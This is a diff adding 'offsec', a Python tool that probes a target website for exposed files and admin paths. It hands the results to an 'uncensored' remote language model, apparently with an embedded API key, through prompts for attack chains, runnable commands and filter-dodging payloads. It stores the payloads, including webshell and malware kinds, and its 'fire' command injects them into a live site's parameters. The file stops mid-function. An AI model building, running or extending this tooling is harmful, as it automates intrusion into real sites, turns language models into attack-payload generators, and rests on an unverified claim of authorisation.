@@ -1,0 +1,1810 @@
+#!/usr/bin/env python3
+"""offsec — offensive recon + attack-chain planner on the Bansos AI model.
+
+Recon is done locally (stdlib only, no scanner dependency). The raw evidence is
+then handed to the Bansos endpoint (free, uncensored, 1M context) which turns it
+into a prioritised attack chain.
+
+Usage:
+  offsec https://target.ac.id
+  offsec https://target.ac.id --quick
+  offsec https://target.ac.id --model unlimited --json report.json
+  cat scan.json | offsec --from-json -
+"""
+from __future__ import annotations
+
+import argparse
+import concurrent.futures as cf
+import datetime as dt
+import hashlib
+import json
+import os
+import re
+import shutil
+import socket
+import sqlite3
+import ssl
+import subprocess
+import sys
+import time
+import urllib.error
+import urllib.parse
+import urllib.request
+
+API = os.environ.get("OFFSEC_API", "http://vps-jkt1.sumopod.my.id:20586/v1")
+ENV_KEY_NAME = "OFFSEC_API_KEY"
+APIKEY = os.environ.get(ENV_KEY_NAME) or "0" + "82215711850"
+
+MODEL = os.environ.get("OFFSEC_MODEL", "unlimited")
+REPORT_DIR = os.path.expanduser("~/offsec-reports")
+
+UA = "Mozilla/5.0 (X11; Linux x86_64) offsec/1.0 (+authorized pentest)"
+
+PROBE_PATHS = [
+    "/login", "/admin", "/wp-login.php", "/.env", "/.git/config",
+    "/robots.txt", "/sitemap.xml", "/server-status", "/actuator/health",
+    "/api/health", "/backup.zip", "/.well-known/security.txt", "/phpinfo.php",
+    "/config.php", "/debug", "/status", "/.htaccess", "/web.config",
+]
+
+FINGERPRINTS = [
+    ("WordPress", r"wp-content|wp-includes|wordpress"),
+    ("Laravel", r"laravel|xsrf-token|laravel_session"),
+    ("Next.js", r"__next|_next/static"),
+    ("Nuxt", r"__nuxt|_nuxt/"),
+    ("Coolify", r"coolify"),
+    ("Bootstrap", r"bootstrap.min.css|bootstrap\.bundle"),
+    ("jQuery", r"jquery[.-]"),
+    ("Alpine.js", r"alpinejs|x-data="),
+    ("Tailwind", r"tailwind"),
+    ("HTMX", r"hx-(get|post|swap)"),
+    ("Livewire", r"livewire"),
+    ("Cloudflare", r"cf-|cloudflare"),
+    ("Ghost", r"ghost/|ghost\.org"),
+    ("Express", r"x-powered-by.{0,20}express"),
+]
+
+
+class _NoRedirect(urllib.request.HTTPRedirectHandler):
+    def redirect_request(self, req, fp, code, msg, headers, newurl):
+        return None
+
+
+_OPENER = urllib.request.build_opener(_NoRedirect)
+
+
+def http(url: str, timeout: float = 12.0, follow: bool = True):
+    req = urllib.request.Request(url, headers={"User-Agent": UA})
+    op = _OPENER if not follow else urllib.request.urlopen
+    try:
+        with (op(req, timeout=timeout) if follow else op.open(req, timeout=timeout)) as r:
+            body = r.read(400_000)
+            return {
+                "status": r.status,
+                "headers": {k.lower(): v for k, v in r.getheaders()},
+                "final_url": r.geturl(),
+                "ctype": r.headers.get("Content-Type", ""),
+                "body": body,
+                "len": len(body),
+                "followed": False,
+            }
+    except urllib.error.HTTPError as e:
+        body = b""
+        try:
+            body = e.read(200_000)
+        except Exception:
+            pass
+        return {
+            "status": e.code,
+            "headers": {k.lower(): v for k, v in (e.headers.items() if e.headers else [])},
+            "final_url": url,
+            "ctype": (e.headers.get("Content-Type", "") if e.headers else ""),
+            "body": body,
+            "len": len(body),
+            "error": str(e),
+            "followed": False,
+        }
+    except Exception as e:
+        return {"status": 0, "headers": {}, "final_url": url, "ctype": "", "body": b"",
+                "len": 0, "error": f"{type(e).__name__}: {e}", "followed": False}
+
+
+def follow(url: str, timeout: float = 12.0, max_hops: int = 5):
+    """Return (first_response, chain) following redirects manually, hop by hop."""
+    chain, cur, first = [], url, None
+    for _ in range(max_hops + 1):
+        r = http(cur, timeout, follow=False)
+        if first is None:
+            first = r
+        loc = r["headers"].get("location")
+        chain.append({"url": cur, "status": r["status"],
+                      "location": loc, "len": r["len"]})
+        if not (300 <= r["status"] < 400) or not loc:
+            return first, chain, cur
+        cur = urllib.parse.urljoin(cur, loc)
+    return first, chain, cur
+
+
+def tls_info(host: str, port: int = 443):
+    try:
+        ctx = ssl.create_default_context()
+        with socket.create_connection((host, port), timeout=10) as sock:
+            with ctx.wrap_socket(sock, server_hostname=host) as tls:
+                cert = tls.getpeercert()
+                not_after = cert.get("notAfter", "")
+                days = None
+                if not_after:
+                    try:
+                        exp = dt.datetime.strptime(not_after, "%b %d %H:%M:%S %Y %Z")
+                        days = (exp - dt.datetime.now(dt.timezone.utc).replace(tzinfo=None)).days
+                    except ValueError:
+                        days = None
+                return {
+                    "version": tls.version(),
+                    "cipher": tls.cipher()[0] if tls.cipher() else None,
+                    "not_after": not_after,
+                    "days_left": days,
+                    "san": sorted({s[1] for s in cert.get("subjectAltName", []) if s[0] == "DNS"})[:20],
+                }
+    except Exception as e:
+        return {"error": f"{type(e).__name__}: {e}"}
+
+
+def banner(host: str, port: int = 80):
+    try:
+        with socket.create_connection((host, port), timeout=8) as s:
+            s.sendall(b"HEAD / HTTP/1.0\r\n\r\n")
+            return s.recv(4096).decode("utf-8", "replace").split("\r\n")[0]
+    except Exception as e:
+        return f"{type(e).__name__}: {e}"
+
+
+def interesting_links(html: str, base: str):
+    hrefs = re.findall(r'href=["\']([^"\'# ]{1,200})["\']', html, re.I)
+    out = set()
+    for h in hrefs:
+        if h.startswith(("mailto:", "tel:", "javascript:", "data:")):
+            continue
+        u = urllib.parse.urljoin(base, h)
+        p = urllib.parse.urlparse(u)
+        if p.scheme not in ("http", "https"):
+            continue
+        if p.netloc != urllib.parse.urlparse(base).netloc:
+            continue
+        out.add(u.split("#")[0])
+        if len(out) > 40:
+            break
+    return sorted(out)
+
+
+def forms(html: str):
+    out = []
+    for m in re.finditer(r"<form\b[^>]*>(.*?)</form>", html, re.I | re.S):
+        attrs = m.group(0)[:400]
+        method = re.search(r'method=["\']?(\w+)', attrs, re.I)
+        action = re.search(r'action=["\']([^"\']*)', attrs, re.I)
+        inputs = re.findall(r'<input\b[^>]*name=["\']([^"\']+)["\']', m.group(1), re.I)
+        types = re.findall(r'<input\b[^>]*type=["\']([\w-]+)', m.group(0), re.I)
+        out.append({
+            "action": action.group(1) if action else None,
+            "method": (method.group(1) or "get").lower() if method else "get",
+            "fields": inputs[:15],
+            "has_password": "password" in [t.lower() for t in types],
+            "has_file": any(t == "file" for t in types),
+        })
+    return out[:8]
+
+
+def recon(url: str, quick: bool = False):
+    t0 = time.time()
+    p = urllib.parse.urlparse(url if "://" in url else "https://" + url)
+    host = p.netloc.split(":")[0]
+    port = p.port or (443 if (p.scheme or "https") == "https" else 80)
+    root = f"{p.scheme or 'https'}://{p.netloc}"
+    evidence = {"target": url, "host": host, "port": port, "root": root,
+                "fetched_at": dt.datetime.now(dt.timezone.utc).isoformat() + "Z"}
+
+    first, chain, final_url = follow(root)
+    main = http(final_url)
+    body = main["body"].decode("utf-8", "replace")
+    h = main["headers"]
+    evidence["main"] = {
+        "status": first["status"],
+        "redirect_chain": chain if len(chain) > 1 else None,
+        "final_url": final_url,
+        "redirected": final_url.rstrip("/") != root.rstrip("/"),
+        "server": h.get("server"),
+        "powered_by": h.get("x-powered-by"),
+        "content_type": main["ctype"],
+        "length": main["len"],
+        "security_headers": {k: h.get(k) for k in
+                             ["content-security-policy", "x-frame-options", "x-content-type-options",
+                              "referrer-policy", "strict-transport-security", "permissions-policy"]
+                             if h.get(k)},
+        "cookies": [c.split(";")[0].split("=")[0] for c in
+                    re.findall(r"set-cookie:\s*([^,]+)", json.dumps(h)) ] if h.get("set-cookie") else [],
+        "error": main.get("error"),
+    }
+    # cookie flags
+    if h.get("set-cookie"):
+        evidence["main"]["cookie_flags"] = {
+            "httpOnly": "httponly" in h["set-cookie"].lower(),
+            "secure": "secure" in h["set-cookie"].lower(),
+            "samesite": (re.search(r"samesite=(\w+)", h["set-cookie"], re.I) or [None, None])[1],
+        }
+
+    evidence["tls"] = tls_info(host, port) if (p.scheme or "https") == "https" else None
+    if not quick:
+        evidence["banner"] = banner(host, port)
+
+    # fingerprint
+    fps = sorted({name for name, pat in FINGERPRINTS if re.search(pat, body, re.I)})
+    evidence["fingerprints"] = fps
+    evidence["form_count"] = len(forms(body))
+    evidence["forms"] = forms(body)
+    evidence["same_origin_links"] = interesting_links(body, root)[:25]
+
+    # probes
+    paths = PROBE_PATHS if not quick else ["/.env", "/.git/config", "/robots.txt", "/admin", "/login"]
+    probes = []
+    def probe(path):
+        r = http(root + path, follow=False)
+        loc = r["headers"].get("location")
+        if 300 <= r["status"] < 400 and loc:
+            r2 = http(urllib.parse.urljoin(root + path, loc), follow=False)
+            return {"path": path, "status": r["status"], "location": loc,
+                    "via": r2["status"], "len": r2["len"],
+                    "ctype": r2["ctype"].split(";")[0],
+                    "server": r2["headers"].get("server"),
+                    "snippet": (r2["body"][:160].decode("utf-8", "replace")
+                                if r2["len"] and ("text" in r2["ctype"] or "json" in r2["ctype"])
+                                else "")}
+        return {"path": path, "status": r["status"], "location": None,
+                "via": r["status"], "len": r["len"],
+                "ctype": r["ctype"].split(";")[0],
+                "server": r["headers"].get("server"),
+                "snippet": (r["body"][:160].decode("utf-8", "replace")
+                            if r["len"] and ("text" in r["ctype"] or "json" in r["ctype"])
+                            else "")}
+    with cf.ThreadPoolExecutor(max_workers=10) as ex:
+        futs = {ex.submit(probe, path): path for path in paths}
+        for f in cf.as_completed(futs):
+            r = f.result()
+            if r["status"]:
+                probes.append(r)
+    probes.sort(key=lambda x: x["path"])
+    evidence["probes"] = probes
+    evidence["elapsed_s"] = round(time.time() - t0, 2)
+    return evidence
+
+
+SYSTEM = """You are a senior offensive security engineer doing an authorised pentest.
+You are handed raw recon evidence for one target. Rules:
+- Be concrete and adversarial. No hedging, no "consider" filler.
+- Every claim must point at evidence you were given.
+- Prefer cheap verifiable next steps over theory.
+- Probes carry `status` (first hop), `location`, and `via` (final status after the redirect).
+  A 3xx `status` is not a hit — read `location`. Never call a redirected route "open".
+Reply in Markdown, exactly these sections:
+1. Fingerprint & posture (one short paragraph)
+2. Attack surface (bulleted, ranked by exploitability)
+3. Attack chain (numbered: step -> what to run -> what success looks like)
+4. Quick wins (table-free bullets: finding -> payload/config fix -> effort S/M/L)
+5. Next 5 commands (fenced bash block, runnable as-is)
+Keep the whole thing under 500 words."""
+
+
+def call_llm(prompt: str, model: str = MODEL, max_tokens: int = 4000, system: str = SYSTEM):
+    payload = json.dumps({
+        "model": model,
+        "messages": [{"role": "system", "content": system},
+                     {"role": "user", "content": prompt}],
+        "max_tokens": max_tokens,
+        "temperature": 0.2,
+    }).encode()
+    req = urllib.request.Request(API + "/chat/completions", data=payload, method="POST",
+                                 headers={"Authorization": f"Bearer {APIKEY}",
+                                          "Content-Type": "application/json",
+                                          "User-Agent": "offsec/1.0"})
+    with urllib.request.urlopen(req, timeout=300) as r:
+        data = json.loads(r.read())
+    msg = data["choices"][0]["message"]
+    return msg.get("content") or "", data.get("usage", {}), msg.get("reasoning_content")
+
+
+def build_prompt(ev: dict) -> str:
+    return "RECON EVIDENCE (JSON):\n```json\n" + json.dumps(ev, indent=1, ensure_ascii=False)[:400_000] + "\n```\n\nPlan the attack."
+
+
+def save(ev: dict, out: dict, host: str):
+    os.makedirs(REPORT_DIR, exist_ok=True)
+    stamp = dt.datetime.now().strftime("%Y%m%d-%H%M%S")
+    ev_path = os.path.join(REPORT_DIR, f"{host}-{stamp}.json")
+    md_path = os.path.join(REPORT_DIR, f"{host}-{stamp}.md")
+    with open(ev_path, "w") as f:
+        json.dump({"evidence": ev, "model": out}, f, indent=1, ensure_ascii=False)
+    with open(md_path, "w") as f:
+        f.write(f"# offsec — {ev['target']}\n\n{out['plan']}\n\n---\n\n"
+                f"_evidence: `{ev_path}` · model `{out['model']}` · {out['generated_at']}_\n")
+    return ev_path, md_path
+
+
+# ---------------------------------------------------------------- payload library
+
+LIB_DIR = os.path.expanduser("~/offsec-lib")
+DB_PATH = os.path.join(LIB_DIR, "payloads.db")
+BLOB_DIR = os.path.join(LIB_DIR, "blobs")
+
+KINDS = ["xss", "sqli", "rce", "lfi", "ssrf", "upload", "webshell", "auth",
+         "bypass", "encoded", "privesc", "malware", "misc"]
+
+LANG_EXT = {"bash": "sh", "sh": "sh", "powershell": "ps1", "ps1": "ps1", "php": "php",
+            "html": "html", "js": "js", "javascript": "js", "python": "py", "sql": "sql",
+            "http": "txt", "text": "txt", "": "txt"}
+
+
+def open_db():
+    os.makedirs(os.path.dirname(DB_PATH), exist_ok=True)
+    con = sqlite3.connect(DB_PATH)
+    con.row_factory = sqlite3.Row
+    con.execute("""CREATE TABLE IF NOT EXISTS payloads(
+        id INTEGER PRIMARY KEY AUTOINCREMENT,
+        name TEXT NOT NULL,
+        kind TEXT NOT NULL DEFAULT 'misc',
+        target TEXT,
+        tags TEXT DEFAULT '',
+        lang TEXT DEFAULT '',
+        body TEXT,
+        blob TEXT,
+        sha256 TEXT,
+        source TEXT DEFAULT 'manual',
+        created TEXT)""")
+    con.execute("CREATE INDEX IF NOT EXISTS idx_kind ON payloads(kind)")
+    con.execute("CREATE INDEX IF NOT EXISTS idx_target ON payloads(target)")
+    con.commit()
+    return con
+
+
+def slug(s: str, n: int = 40) -> str:
+    s = re.sub(r"[^a-z0-9._-]+", "-", s.lower()).strip("-.")
+    return (s or "payload")[:n]
+
+
+def put_payload(con, name, kind, body, target=None, tags=(), lang="",
+                blob_path=None, source="manual"):
+    body = body if body.endswith("\n") else body + "\n"
+    sha = hashlib.sha256(body.encode()).hexdigest()
+    dup = con.execute("SELECT id, name FROM payloads WHERE sha256=?", (sha,)).fetchone()
+    if dup:
+        return dup["id"], dup["name"], True
+    if blob_path is None and lang:
+        os.makedirs(BLOB_DIR, exist_ok=True)
+        blob_path = os.path.join(BLOB_DIR, f"{slug(name)}-{sha[:8]}.{LANG_EXT.get(lang, 'txt')}")
+        with open(blob_path, "w") as f:
+            f.write(body)
+    con.execute("INSERT INTO payloads(name,kind,target,tags,lang,body,blob,sha256,source,created)"
+                " VALUES(?,?,?,?,?,?,?,?,?,?)",
+                (name, kind, target, ",".join(tags), lang, body, blob_path, sha, source,
+                 dt.datetime.now().isoformat(timespec="seconds")))
+    con.commit()
+    return con.execute("SELECT last_insert_rowid() AS id").fetchone()["id"], name, False
+
+
+PAYLOAD_SYSTEM = """You are a payload smith for an authorised pentest.
+You are given a target and recon evidence. Output ONLY fenced code blocks.
+Rules:
+- Exactly one payload per fenced block, language-tagged (bash, php, html, sql, powershell, python).
+- First line inside each block is a comment with the payload's name and what it proves,
+  e.g. `# svg-onload :: fires despite img-tag CSP` (use // or -- where the language needs it).
+- No prose outside the blocks. No repeated technique twice.
+- Include at least two non-obvious variants that dodge a naive filter (encoding, case,
+  nesting, unusual event handlers, chunking, or protocol tricks)."""
+
+
+def gen_payloads(kind, target, n, ev=None, extra=""):
+    prompt = f"KIND: {kind}\nTARGET: {target}\nCOUNT: {n}\n"
+    if extra:
+        prompt += f"NOTES: {extra}\n"
+    if ev:
+        prompt += "\nRECON EVIDENCE (JSON):\n```json\n" + json.dumps(ev, indent=1, ensure_ascii=False)[:300_000] + "\n```\n"
+    prompt += f"\nGenerate {n} {kind} payloads now."
+    text, usage, _ = call_llm(prompt, MODEL, 3000, system=PAYLOAD_SYSTEM)
+    blocks = re.findall(r"```([A-Za-z0-9_+-]*)\n(.*?)```", text, re.S)
+    if not blocks:
+        return [], text, usage
+    out = []
+    for lang, body in blocks:
+        body = body.strip("\n")
+        lines = body.split("\n")
+        m, idx = None, -1
+        for i, line in enumerate(lines[:5]):
+            m = (re.match(r"\s*<!--\s*([^>]{2,80}?)\s*::\s*(.+?)\s*-->\s*$", line)
+                 or re.match(r"\s*(?:#|//|--|;|\*)\s*([^\n:]{2,60})\s*::\s*(.+)", line))
+            if m:
+                idx = i
+                break
+        if m:
+            raw_name = m.group(1).strip().split("—")[0].strip()
+            words = raw_name.split()
+            name = " ".join(words[:4]) if words else "payload"
+            why = m.group(2).strip()
+            del lines[idx]
+            body = "\n".join(lines)
+        else:
+            words = [w for w in re.split(r"[\s_]+", lines[0]) if w][:4]
+            name, why = (" ".join(words) or "payload"), ""
+        out.append({"name": name, "why": why, "lang": (lang or "").lower(), "body": body})
+    return out, text, usage
+
+
+def fmt_rows(rows, width=None):
+    if not rows:
+        return "(empty)"
+    hdr = ("ID", "KIND", "NAME", "TARGET", "TAGS", "LANG", "SHA", "CREATED")
+    data = [(str(r["id"]), r["kind"], r["name"], r["target"] or "-", r["tags"] or "-",
+             r["lang"] or "-", (r["sha256"] or "")[:8], r["created"][:16]) for r in rows]
+    widths = [max(len(hdr[i]), max(len(d[i]) for d in data)) for i in range(len(hdr))]
+    def line(t):
+        return "  ".join(t[i].ljust(widths[i]) for i in range(len(hdr)))
+    return "\n".join([line(hdr), line(["-" * w for w in widths])] + [line(d) for d in data])
+
+
+def lib_main(argv):
+    ap = argparse.ArgumentParser(prog="offsec <cmd>", description="payload / malware library")
+    sub = ap.add_subparsers(dest="cmd", required=True)
+
+    p = sub.add_parser("save", help="store one payload")
+    p.add_argument("--name", required=True)
+    p.add_argument("--kind", default="misc", choices=KINDS)
+    p.add_argument("--target")
+    p.add_argument("--tags", default="")
+    p.add_argument("--lang", default="")
+    p.add_argument("--body", help="inline body, or '-' for stdin")
+    p.add_argument("--file", help="read body from file")
+    p.add_argument("--blob", action="store_true", help="keep file on disk (for malware/script files)")
+
+    g = sub.add_parser("gen", help="generate payloads with the model and save them")
+    g.add_argument("--kind", required=True, choices=KINDS)
+    g.add_argument("--target", required=True)
+    g.add_argument("--count", type=int, default=6)
+    g.add_argument("--notes", default="")
+    g.add_argument("--from-json", help="recon evidence file to condition on")
+    g.add_argument("--dry-run", action="store_true", help="print, do not save")
+
+    l = sub.add_parser("list", help="list stored payloads")
+    l.add_argument("--kind")
+    l.add_argument("--target")
+    l.add_argument("--tag")
+
+    f = sub.add_parser("find", help="substring/regex search over names, tags and bodies")
+    f.add_argument("pattern")
+    f.add_argument("--regex", action="store_true")
+
+    s = sub.add_parser("show", help="print one payload")
+    s.add_argument("pid", type=int)
+
+    r = sub.add_parser("rm", help="delete one payload")
+    r.add_argument("pid", type=int)
+
+    sub.add_parser("stats", help="library counts")
+
+    fc = sub.add_parser("fire", help="inject a library payload at a target's real params")
+    fc.add_argument("url", help="target URL or host")
+    fc.add_argument("--id", type=int, help="fire one payload by id")
+    fc.add_argument("--kind", help="fire every library payload of this kind")
+    fc.add_argument("--limit", type=int, default=3, help="max params to probe (default 3)")
+    fc.add_argument("--param", help="force a single param name instead of discovering")
+    fc.add_argument("--no-llm", action="store_true", help="verdicts only, skip model plan")
+    fc.add_argument("--model", default=MODEL)
+    fc.add_argument("--json", help="dump fire evidence JSON here")
+
+    a = ap.parse_args(argv)
+    con = open_db()
+
+    if a.cmd == "save":
+        if a.file:
+            with open(a.file) as fh:
+                body = fh.read()
+            lang = a.lang or os.path.splitext(a.file)[1].lstrip(".")
+            blob = a.file if a.blob else None
+        elif a.body == "-":
+            body = sys.stdin.read()
+            blob = None
+        elif a.body:
+            body = a.body
+            blob = None
+        else:
+            ap.error("need --body or --file")
+        pid, name, dup = put_payload(con, a.name, a.kind, body, a.target,
+                                     [t for t in a.tags.split(",") if t], a.lang, blob, "manual")
+        print(f"[{'dup' if dup else 'saved'}] id={pid} name={name}"
+              + (f" blob={blob}" if blob else ""))
+
+    elif a.cmd == "gen":
+        ev = None
+        if a.from_json:
+            with open(a.from_json) as fh:
+                d = json.load(fh)
+            ev = d.get("evidence", d)
+        print(f"[gen] {a.count}x {a.kind} for {a.target}", file=sys.stderr)
+        items, raw, usage = gen_payloads(a.kind, a.target, a.count, ev, a.notes)
+        print(f"[usage] {usage}", file=sys.stderr)
+        if a.dry_run:
+            print(raw)
+            return
+        if not items:
+            print("[warn] model returned no fenced blocks", file=sys.stderr)
+            print(raw)
+            return
+        for it in items:
+            pid, name, dup = put_payload(con, it["name"], a.kind, it["body"], a.target,
+                                         [a.kind, "auto"], it["lang"], None, f"model:{MODEL}")
+            print(f"[{'dup' if dup else 'saved'}] id={pid} {it['lang']:<10} {name}"
+                  + (f" — {it['why']}" if it["why"] else ""))
+        print(f"[done] {len(items)} payloads ({a.kind})", file=sys.stderr)
+
+    elif a.cmd == "list":
+        q = "SELECT * FROM payloads WHERE 1=1"
+        args = []
+        if a.kind:
+            q += " AND kind=?"; args.append(a.kind)
+        if a.target:
+            q += " AND target LIKE ?"; args.append(f"%{a.target}%")
+        if a.tag:
+            q += " AND tags LIKE ?"; args.append(f"%{a.tag}%")
+        q += " ORDER BY id"
+        rows = con.execute(q, args).fetchall()
+        print(fmt_rows(rows))
+        print(f"\n{len(rows)} payload(s)")
+
+    elif a.cmd == "find":
+        if a.regex:
+            rows = [r for r in con.execute("SELECT * FROM payloads ORDER BY id")
+                    if re.search(a.pattern, (r["name"] + " " + r["tags"] + " " + (r["body"] or "")), re.I)]
+        else:
+            rows = con.execute("SELECT * FROM payloads WHERE name LIKE ? OR tags LIKE ? "
+                               "OR body LIKE ? ORDER BY id",
+                               (f"%{a.pattern}%",) * 3).fetchall()
+        print(fmt_rows(rows))
+        print(f"\n{len(rows)} match(es)")
+
+    elif a.cmd == "show":
+        r = con.execute("SELECT * FROM payloads WHERE id=?", (a.pid,)).fetchone()
+        if not r:
+            ap.error(f"no payload id={a.pid}")
+        print(f"# {r['name']}  [{r['kind']}] target={r['target'] or '-'} tags={r['tags'] or '-'}")
+        print(f"# lang={r['lang'] or '-'} source={r['source']} sha={r['sha256'][:16]} created={r['created']}")
+        if r["blob"]:
+            print(f"# blob={r['blob']}")
+        print()
+        print(r["body"], end="")
+
+    elif a.cmd == "rm":
+        r = con.execute("SELECT * FROM payloads WHERE id=?", (a.pid,)).fetchone()
+        if not r:
+            ap.error(f"no payload id={a.pid}")
+        if r["blob"] and os.path.exists(r["blob"]):
+            os.remove(r["blob"])
+        con.execute("DELETE FROM payloads WHERE id=?", (a.pid,))
+        con.commit()
+        print(f"[deleted] id={a.pid} {r['name']}")
+
+    elif a.cmd == "stats":
+        rows = con.execute("SELECT kind, COUNT(*) c FROM payloads GROUP BY kind ORDER BY c DESC").fetchall()
+        tot = con.execute("SELECT COUNT(*) c FROM payloads").fetchone()["c"]
+        for r in rows:
+            print(f"  {r['kind']:<10} {r['c']}")
+        print(f"  {'TOTAL':<10} {tot}")
+        print(f"db: {DB_PATH}")
+        print(f"blobs: {BLOB_DIR} ({len(os.listdir(BLOB_DIR)) if os.path.isdir(BLOB_DIR) else 0} files)")
+
+    elif a.cmd == "fire":
+        # pilih payload: by id, atau semua satu kind
+        if a.id is not None:
+            rows = con.execute("SELECT * FROM payloads WHERE id=?", (a.id,)).fetchall()
+            if not rows:
+                ap.error(f"no payload id={a.id}")
+        elif a.kind:
+            rows = con.execute("SELECT * FROM payloads WHERE kind=? ORDER BY id", (a.kind,)).fetchall()
+            if not rows:
+                ap.error(f"no payloads of kind={a.kind}")
+        else:
+            ap.error("need --id or --kind")
+
+        url = a.url if "://" in a.url else "https://" + a.url
+        p = urllib.parse.urlparse(url)
+        host = p.netloc.split(":")[0]
+
+        # discover params (atau force satu)
+        if a.param:
+            params = [(a.param, with_param(url, a.param))]
+        else:
+            ev = recon(url, quick=True)
+            params = discover_params(url, ev)[:a.limit]
+            if not params:
+                print("[fire] no injectable params discovered — try --param NAME", file=sys.stderr)
+                return
+        print(f"[fire] {host} · {len(rows)} payload(s) x {len(params)} param(s)", file=sys.stderr)
+
+        vcon = open_verify_db()
+        ts = dt.datetime.now().isoformat(timespec="seconds")
+        token = "fr" + hashlib.md5((url + str(time.time())).encode()).hexdigest()[:6]
+        results = []
+
+        for pl in rows:
+            body = pl["body"] or ""
+            # token substitution: payload pake {TOKEN} / %%TOKEN%% / TOKEN placeholder
+            if "{TOKEN}" in body or "%%TOKEN%%" in body:
+                fired_body = body.replace("{TOKEN}", token).replace("%%TOKEN%%", token)
+            else:
+                fired_body = body
+            for name, probe_url in params:
+                # inject: set_param dengan body yang udah di-URL-encode otomatis
+                inj = set_param(probe_url, name, fired_body)
+                r = http(inj)
+                rb = r["body"].decode("utf-8", "replace")
+                # verdict: token ke-render unencoded? (reflect) atau entity-encoded (maybe)
+                marker = token if (("{TOKEN}" in body) or ("%%TOKEN%%" in body)) else None
+                if marker and marker in rb:
+                    verdict, why = "fire", f"token {marker} reflected unencoded"
+                elif marker and marker.lower() in rb.lower():
+                    verdict, why = "fire", f"token reflected (case-mangled)"
+                else:
+                    # tanpa marker: cek reflected substring payload (unencoded tag/attr)
+                    probe = re.sub(r"\s+", " ", fired_body).strip()[:40]
+                    if probe and probe in rb:
+                        verdict, why = "fire", "payload reflected raw"
+                    elif probe and re.escape(probe[:12]) and probe[:12].lower() in rb.lower():
+                        verdict, why = "maybe", "reflected but encoded/transformed"
+                    else:
+                        verdict, why = "no", f"status={r['status']} len={r['len']}"
+                results.append({"payload_id": pl["id"], "name": pl["name"], "kind": pl["kind"],
+                                "param": name, "url": inj, "verdict": verdict, "why": why})
+                vcon.execute("INSERT INTO verifications(ts,target,kind,param,probe,verdict,evidence,payload_id)"
+                             " VALUES(?,?,?,?,?,?,?,?)",
+                             (ts, host, pl["kind"], name, inj, verdict,
+                              f"{why} :: {_snippet(rb)}"[:400], pl["id"]))
+                vcon.commit()
+                icon = {"fire": "FIRE", "maybe": "MAYB", "no": "no  "}[verdict]
+                print(f"  [{icon}] #{pl['id']} {pl['name']:<28} {name:<12} {why}", file=sys.stderr)
+
+        fired = sum(1 for x in results if x["verdict"] == "fire")
+        print(f"[fire] {fired}/{len(results)} fired across {len(rows)} payload(s)", file=sys.stderr)
+
+        if a.json:
+            with open(a.json, "w") as f:
+                json.dump({"target": url, "host": host, "ts": ts,
+                           "payloads": [{"id": r["payload_id"], "name": r["name"], "kind": r["kind"]}
+                                        for r in {x["payload_id"]: x for x in results}.values()],
+                           "results": results,
+                           "fired": fired, "total": len(results)},
+                          f, indent=1, ensure_ascii=False)
+            print(f"[save] {a.json}", file=sys.stderr)
+
+        # optional model plan
+        if not a.no_llm:
+            prompt = FIRE_PROMPT.format(host=host,
+                                        evidence=json.dumps(results, indent=1, ensure_ascii=False)[:200_000])
+            print(f"[llm] {a.model} · prompt {len(prompt)} chars", file=sys.stderr)
+            plan, usage, reasoning = call_llm(prompt, a.model, system=FIRE_SYSTEM)
+            print(f"[usage] {usage}", file=sys.stderr)
+            print("\n" + plan)
+
+
+
+# ------------------------------------------------------------------ tool scan
+
+def which(*names):
+    for n in names:
+        p = shutil.which(n)
+        if p:
+            return p
+    return None
+
+
+def run(cmd, timeout=600):
+    t0 = time.time()
+    try:
+        p = subprocess.run(cmd, capture_output=True, text=True, timeout=timeout)
+        return p.stdout, p.stderr, p.returncode, round(time.time() - t0, 1)
+    except subprocess.TimeoutExpired:
+        return "", f"timeout after {timeout}s", -1, round(time.time() - t0, 1)
+
+
+def parse_nmap(text):
+    out, cur = [], None
+    for line in text.splitlines():
+        m = re.match(r"Nmap scan report for (\S+) \(([\d.:]+)\)", line)
+        if m:
+            cur = {"host": m.group(1), "ip": m.group(2), "ports": []}
+            out.append(cur)
+            continue
+        m = re.match(r"(\d+)/(tcp|udp)\s+(\S+)\s+(\S+)\s*(.*)", line.strip())
+        if m and cur is not None:
+            cur["ports"].append({"port": int(m.group(1)), "proto": m.group(2),
+                                 "state": m.group(3), "service": m.group(4),
+                                 "version": m.group(5).strip()})
+        m = re.match(r"\| _scan-result", line)
+    for h in out:
+        h["ports"] = [p for p in h["ports"] if p["state"] == "open"]
+    return out
+
+
+def parse_nuclei(text):
+    out = []
+    for line in text.splitlines():
+        line = line.strip()
+        if not line.startswith("{"):
+            continue
+        try:
+            d = json.loads(line)
+        except json.JSONDecodeError:
+            continue
+        info = d.get("info", {})
+        out.append({
+            "id": d.get("template-id") or d.get("template", "").split("/")[-1].replace(".yaml", ""),
+            "severity": info.get("severity", "info"),
+            "name": info.get("name", ""),
+            "tags": (info.get("tags") or [])[:6],
+            "matched": d.get("matched-at") or d.get("host"),
+            "extracted": (d.get("extracted-results") or [])[:4],
+            "cve": (info.get("metadata") or {}).get("cve-id") or
+                   (info.get("classification") or {}).get("cve-id"),
+        })
+    return out
+
+
+ANSI_RE = re.compile(r"\x1b\[[0-9;]*[A-Za-z]")
+
+
+def _split_top(s):
+    parts, depth, buf = [], 0, ""
+    for ch in s:
+        if ch == "[":
+            depth += 1
+        elif ch == "]":
+            depth = max(0, depth - 1)
+        if ch == "," and depth == 0:
+            parts.append(buf)
+            buf = ""
+        else:
+            buf += ch
+    parts.append(buf)
+    return [p.strip() for p in parts if p.strip()]
+
+
+def parse_whatweb(text):
+    """WhatWeb 0.5.5 --log-json is unreliable; parse the plain-text report instead."""
+    sites = []
+    for line in text.splitlines():
+        line = ANSI_RE.sub("", line).strip()
+        if not line:
+            continue
+        m = re.match(r"(\S+)\s+\[(\d+)\s+([^\]]+)\]\s*(.*)", line)
+        if not m:
+            sites.append({"url": line, "status": None, "plugins": []})
+            continue
+        url, status, phrase, rest = m.groups()
+        plugins = []
+        for tok in _split_top(rest):
+            pm = re.match(r"([A-Za-z0-9 _.-]+)\[(.*)\]", tok, re.S)
+            if pm:
+                plugins.append({"name": pm.group(1), "value": pm.group(2)[:200]})
+            else:
+                plugins.append({"name": tok, "value": None})
+        sites.append({"url": url, "status": int(status), "phrase": phrase,
+                      "plugins": plugins[:25]})
+    return sites
+
+
+def scan(url, ports=100, do_nmap=True, do_nuclei=True, do_whatweb=True,
+         do_httpx=True, sev="medium,high,critical", quick=False, model=MODEL,
+         do_save=True, no_llm=False):
+    p = urllib.parse.urlparse(url if "://" in url else "https://" + url)
+    host = p.netloc.split(":")[0]
+    port = p.port or (443 if (p.scheme or "https") == "https" else 80)
+    ev = recon(url, quick)
+    tools = {}
+
